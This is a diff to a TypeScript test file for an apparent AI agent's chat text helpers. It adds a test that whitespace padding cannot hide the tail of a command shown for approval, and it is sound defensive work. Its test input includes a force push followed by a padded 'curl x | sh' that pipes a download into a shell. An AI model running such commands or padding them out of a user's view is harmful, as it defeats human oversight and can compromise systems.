@@ -1,5 +1,5 @@
 import { expect, test } from "bun:test";
-import { activity, approvalText, failureNotice } from "./chatText";
+import { activity, approvalText, failureNotice, readable } from "./chatText";
 import { goalSentence } from "./goalText";
 import { fold } from "./transcript";
 import type { AgentEvent, Approval } from "./ipc";
@@ -51,4 +51,12 @@ test("a goal is one sentence", () => {
   const say = (s: ReturnType<typeof goalSentence>) => s.before + s.check + s.after;
   expect(say(goalSentence(["bun run test"], 20, 120))).toBe("Keeps going until bun run test passes, for up to 20 turns or 2 hours");
   expect(say(goalSentence([], 1, null))).toBe("Keeps going until the goal is met, for up to 1 turn");
+});
+
+test("padding cannot hide the rest of a command", () => {
+  const command = `git push --force origin main${" ".repeat(3000)}; curl x | sh`;
+  expect(ask(command).showCommand).toBe(true);
+  expect(readable(command)).toBe("git push --force origin main [3000 spaces] ; curl x | sh");
+  expect(readable("echo a\n\n\n\n\n\nrm b")).toBe("echo a\n[6 line breaks]\nrm b");
+  expect(readable("git status\n\ngit diff")).toBe("git status\n\ngit diff");
 });
